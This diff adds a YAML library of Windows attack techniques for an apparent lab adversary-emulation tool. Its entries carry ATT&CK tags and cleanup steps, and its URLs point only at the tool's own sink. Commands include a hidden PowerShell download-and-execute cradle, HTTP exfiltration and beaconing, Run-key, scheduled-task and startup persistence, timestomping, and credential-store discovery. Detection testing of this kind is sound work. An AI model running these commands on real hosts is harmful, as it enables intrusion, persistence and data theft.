@@ -1,0 +1,464 @@
+# Spoor technique library — Windows (v0.1)
+#
+# Every command here is executed remotely (WinRM or WMI) on a lab host. Rules, enforced by
+# spoor/library.py on load and by tests/test_library.py:
+#   * ids are unique kebab-case; tactic is one of the phase names or "benign"
+#   * modifies_system: true  =>  a cleanup command is required
+#   * URLs may only point at @@sink@@ (Spoor's own sink) or a *.invalid domain
+#   * a denylist rejects credential dumping, AV tampering, log clearing and destructive commands
+#   * powershell (non-encoded) commands must not contain double quotes, so they survive being
+#     wrapped in  powershell.exe -Command "..."  when sent over WMI
+#
+# Placeholders filled by the generator:
+#   @@name@@  believable random name, e.g. updateSync42   (fixed per technique instance)
+#   @@hex@@   random 8-hex token, e.g. 3fa9c01d            (fixed per technique instance)
+#   @@sink@@  sink base URL, e.g. http://10.0.0.5:8000/sink
+#
+# Optional fields: repeat / repeat_interval (beacon-style), channels (restrict), ok_exit_codes.
+# Keep command lines exactly as written: realism depends on them.
+
+# ---------------------------------------------------------------- execution
+- id: exec-ps-encoded
+  name: Encoded PowerShell command
+  attack_id: T1059.001
+  tactic: execution
+  shell: powershell_encoded
+  command: "whoami; hostname; Write-Output 'spoor-@@hex@@'"
+  modifies_system: false
+  loudness: 3
+  weight: 4
+
+- id: exec-cmd-chain
+  name: Chained cmd.exe commands
+  attack_id: T1059.003
+  tactic: execution
+  shell: cmd
+  command: 'echo @@hex@@ & whoami & hostname & ver'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: exec-ps-cradle
+  name: PowerShell download cradle (in-lab stage)
+  attack_id: T1105
+  tactic: execution
+  shell: cmd
+  command: >-
+    powershell.exe -NoP -W Hidden -C "IEX (New-Object Net.WebClient).DownloadString('@@sink@@/stage/@@hex@@.ps1')"
+  modifies_system: false
+  loudness: 3
+  weight: 3
+
+- id: exec-cim-process
+  name: WMI process creation via CIM
+  attack_id: T1047
+  tactic: execution
+  shell: powershell
+  command: "Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd /c whoami > NUL'}"
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+# ---------------------------------------------------------------- defense-evasion
+- id: evas-defender-prefs
+  name: Query Defender preferences
+  attack_id: T1562.001
+  tactic: defense-evasion
+  shell: powershell
+  command: 'Get-MpPreference | Select-Object -Property DisableRealtimeMonitoring,ExclusionPath,ExclusionExtension,ExclusionProcess'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: evas-hidden-file
+  name: Hidden file in %TEMP%
+  attack_id: T1564.001
+  tactic: defense-evasion
+  shell: cmd
+  command: 'echo @@hex@@ > "%TEMP%\@@name@@.dat" & attrib +h "%TEMP%\@@name@@.dat"'
+  cleanup: 'attrib -h "%TEMP%\@@name@@.dat" & del /f /q "%TEMP%\@@name@@.dat"'
+  modifies_system: true
+  loudness: 1
+  weight: 2
+
+- id: evas-timestomp
+  name: Timestomp a staged file
+  attack_id: T1070.006
+  tactic: defense-evasion
+  shell: powershell
+  command: "$p = Join-Path $env:TEMP '@@name@@.log'; Set-Content -Path $p -Value '@@hex@@'; $old = (Get-Date).AddYears(-2); (Get-Item $p).CreationTime = $old; (Get-Item $p).LastWriteTime = $old"
+  cleanup: "Remove-Item -Path (Join-Path $env:TEMP '@@name@@.log') -Force -ErrorAction SilentlyContinue"
+  modifies_system: true
+  loudness: 1
+  weight: 2
+
+- id: evas-eventlog-query
+  name: Query Security event log status
+  attack_id: T1070.001
+  tactic: defense-evasion
+  shell: cmd
+  command: 'wevtutil gli Security'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+# ---------------------------------------------------------------- discovery
+- id: disc-whoami-all
+  name: Current user and privileges
+  attack_id: T1033
+  tactic: discovery
+  shell: cmd
+  command: 'whoami /all'
+  modifies_system: false
+  loudness: 2
+  weight: 4
+
+- id: disc-net-user
+  name: Local account discovery
+  attack_id: T1087.001
+  tactic: discovery
+  shell: cmd
+  command: 'net user'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: disc-local-admins
+  name: Local administrators group
+  attack_id: T1069.001
+  tactic: discovery
+  shell: cmd
+  command: 'net localgroup administrators'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: disc-systeminfo
+  name: System information
+  attack_id: T1082
+  tactic: discovery
+  shell: cmd
+  command: 'systeminfo'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: disc-ipconfig
+  name: Network configuration
+  attack_id: T1016
+  tactic: discovery
+  shell: cmd
+  command: 'ipconfig /all'
+  modifies_system: false
+  loudness: 1
+  weight: 3
+
+- id: disc-netstat
+  name: Network connections
+  attack_id: T1049
+  tactic: discovery
+  shell: cmd
+  command: 'netstat -ano'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: disc-tasklist
+  name: Process and service discovery
+  attack_id: T1057
+  tactic: discovery
+  shell: cmd
+  command: 'tasklist /svc'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: disc-nltest
+  name: Domain trust discovery
+  attack_id: T1482
+  tactic: discovery
+  shell: cmd
+  command: 'nltest /domain_trusts'
+  modifies_system: false
+  loudness: 3
+  weight: 2
+  ok_exit_codes: [0, 1]
+
+- id: disc-net-view
+  name: Network share discovery
+  attack_id: T1135
+  tactic: discovery
+  shell: cmd
+  command: 'net view'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+  ok_exit_codes: [0, 1, 2]
+
+- id: disc-av-query
+  name: Security product discovery
+  attack_id: T1518.001
+  tactic: discovery
+  shell: powershell
+  command: 'Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct | Select-Object -Property displayName,productState'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+# ---------------------------------------------------------------- persistence
+- id: pers-schtask
+  name: Scheduled task persistence
+  attack_id: T1053.005
+  tactic: persistence
+  shell: cmd
+  command: 'schtasks /create /tn "@@name@@" /tr "cmd.exe /c echo spoor" /sc onlogon /f'
+  cleanup: 'schtasks /delete /tn "@@name@@" /f'
+  modifies_system: true
+  loudness: 2
+  weight: 3
+
+- id: pers-runkey
+  name: Registry Run key persistence
+  attack_id: T1547.001
+  tactic: persistence
+  shell: cmd
+  command: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v @@name@@ /t REG_SZ /d "cmd.exe /c echo spoor-@@hex@@" /f'
+  cleanup: 'reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v @@name@@ /f'
+  modifies_system: true
+  loudness: 2
+  weight: 3
+
+- id: pers-startup-folder
+  name: Startup folder batch file
+  attack_id: T1547.001
+  tactic: persistence
+  shell: powershell
+  command: "$f = Join-Path ([Environment]::GetFolderPath('Startup')) '@@name@@.bat'; Set-Content -Path $f -Value '@echo spoor-@@hex@@'"
+  cleanup: "Remove-Item -Path (Join-Path ([Environment]::GetFolderPath('Startup')) '@@name@@.bat') -Force -ErrorAction SilentlyContinue"
+  modifies_system: true
+  loudness: 1
+  weight: 2
+
+# ---------------------------------------------------------------- credential-access
+- id: cred-cmdkey
+  name: List stored credentials (cmdkey)
+  attack_id: T1555.004
+  tactic: credential-access
+  shell: cmd
+  command: 'cmdkey /list'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+- id: cred-vaultcmd
+  name: List Windows Vault (vaultcmd)
+  attack_id: T1555.004
+  tactic: credential-access
+  shell: cmd
+  command: 'vaultcmd /list'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+- id: cred-browser-path
+  name: Locate browser credential stores (no read)
+  attack_id: T1555.003
+  tactic: credential-access
+  shell: powershell
+  command: "Get-ChildItem -Path (Join-Path $env:LOCALAPPDATA 'Google\\Chrome\\User Data') -Filter 'Login Data*' -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName"
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+- id: cred-file-grep
+  name: Search documents for passwords
+  attack_id: T1552.001
+  tactic: credential-access
+  shell: cmd
+  command: 'findstr /s /i /m password "%USERPROFILE%\Documents\*.txt"'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+  ok_exit_codes: [0, 1]
+
+# ---------------------------------------------------------------- lateral-movement
+- id: lat-admin-share
+  name: Admin share access
+  attack_id: T1021.002
+  tactic: lateral-movement
+  shell: cmd
+  command: 'dir \\localhost\C$'
+  modifies_system: false
+  loudness: 2
+  weight: 2
+
+- id: lat-winrm-probe
+  name: WinRM port probe
+  attack_id: T1021.006
+  tactic: lateral-movement
+  shell: powershell
+  command: 'Test-NetConnection -ComputerName 127.0.0.1 -Port 5985 -InformationLevel Quiet'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+# ---------------------------------------------------------------- command-and-control
+- id: c2-http-beacon
+  name: HTTP beacon to sink
+  attack_id: T1071.001
+  tactic: command-and-control
+  shell: powershell
+  command: "Invoke-WebRequest -Uri '@@sink@@/beacon/@@hex@@' -UserAgent 'Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)' -UseBasicParsing | Out-Null"
+  modifies_system: false
+  loudness: 2
+  weight: 4
+  repeat: [4, 8]
+  repeat_interval: [30, 90]
+
+- id: c2-dns-beacon
+  name: DNS beacon (.invalid)
+  attack_id: T1071.004
+  tactic: command-and-control
+  shell: cmd
+  command: 'nslookup @@hex@@.c2-@@name@@.invalid'
+  modifies_system: false
+  loudness: 2
+  weight: 3
+  repeat: [5, 10]
+  repeat_interval: [20, 60]
+  ok_exit_codes: [0, 1]
+
+# ---------------------------------------------------------------- collection
+- id: coll-stage-archive
+  name: Stage and archive files
+  attack_id: T1560.001
+  tactic: collection
+  shell: powershell
+  command: "$ProgressPreference = 'SilentlyContinue'; $d = Join-Path $env:TEMP '@@name@@'; New-Item -ItemType Directory -Path $d -Force | Out-Null; 1..5 | ForEach-Object { Set-Content -Path (Join-Path $d ('doc' + $_ + '.txt')) -Value ([guid]::NewGuid().ToString()) }; Compress-Archive -Path (Join-Path $d '*') -DestinationPath (Join-Path $env:TEMP '@@name@@.zip') -Force"
+  cleanup: "Remove-Item -Path (Join-Path $env:TEMP '@@name@@') -Recurse -Force -ErrorAction SilentlyContinue; Remove-Item -Path (Join-Path $env:TEMP '@@name@@.zip') -Force -ErrorAction SilentlyContinue"
+  modifies_system: true
+  loudness: 2
+  weight: 3
+
+- id: coll-clipboard
+  name: Clipboard collection
+  attack_id: T1115
+  tactic: collection
+  shell: powershell
+  command: 'Get-Clipboard'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+# ---------------------------------------------------------------- exfiltration
+- id: exfil-http-post
+  name: Exfiltrate data over HTTP POST (to sink)
+  attack_id: T1041
+  tactic: exfiltration
+  shell: powershell
+  command: "$f = Join-Path $env:TEMP '@@name@@.bin'; try { $b = New-Object byte[] 4096; (New-Object Random).NextBytes($b); [IO.File]::WriteAllBytes($f, $b); Invoke-WebRequest -Uri '@@sink@@/up/@@hex@@' -Method Post -InFile $f -ContentType 'application/octet-stream' -UseBasicParsing | Out-Null } finally { Remove-Item -Path $f -Force -ErrorAction SilentlyContinue }"
+  modifies_system: false
+  loudness: 2
+  weight: 3
+
+# ---------------------------------------------------------------- benign noise
+# Overlap with attack commands (ipconfig, tasklist) is deliberate: analysts must use context.
+- id: noise-ping
+  name: Ping localhost
+  tactic: benign
+  shell: cmd
+  command: 'ping -n 2 127.0.0.1'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-nslookup
+  name: Resolve a common domain
+  tactic: benign
+  shell: cmd
+  command: 'nslookup microsoft.com'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+  ok_exit_codes: [0, 1]
+
+- id: noise-process-top
+  name: Top processes by CPU
+  tactic: benign
+  shell: powershell
+  command: 'Get-Process | Sort-Object -Property CPU -Descending | Select-Object -First 5 -Property Name,Id,CPU'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-services
+  name: List running services
+  tactic: benign
+  shell: powershell
+  command: "Get-Service | Where-Object Status -eq 'Running' | Select-Object -First 10 -Property Name"
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-ipconfig
+  name: Check IP address
+  tactic: benign
+  shell: cmd
+  command: 'ipconfig'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-tasklist
+  name: List processes
+  tactic: benign
+  shell: cmd
+  command: 'tasklist'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-list-docs
+  name: List Documents folder
+  tactic: benign
+  shell: powershell
+  command: "Get-ChildItem -Path ([Environment]::GetFolderPath('MyDocuments')) -ErrorAction SilentlyContinue | Select-Object -First 10 -Property Name"
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-notepad
+  name: Open and close Notepad
+  tactic: benign
+  shell: powershell
+  command: '$p = Start-Process -FilePath notepad.exe -PassThru; Start-Sleep -Seconds 2; Stop-Process -Id $p.Id -Force'
+  modifies_system: false
+  loudness: 1
+  weight: 1
+
+- id: noise-benign-web
+  name: Fetch an intranet page
+  tactic: benign
+  shell: powershell
+  command: "Invoke-WebRequest -Uri '@@sink@@/benign' -UseBasicParsing | Out-Null"
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-system-events
+  name: Read recent System events
+  tactic: benign
+  shell: powershell
+  command: 'Get-WinEvent -LogName System -MaxEvents 5 | Select-Object -Property TimeCreated,Id'
+  modifies_system: false
+  loudness: 1
+  weight: 2
+
+- id: noise-schtasks-query
+  name: List scheduled tasks
+  tactic: benign
+  shell: cmd
+  command: 'schtasks /query /fo LIST'
+  modifies_system: false
+  loudness: 1
+  weight: 1
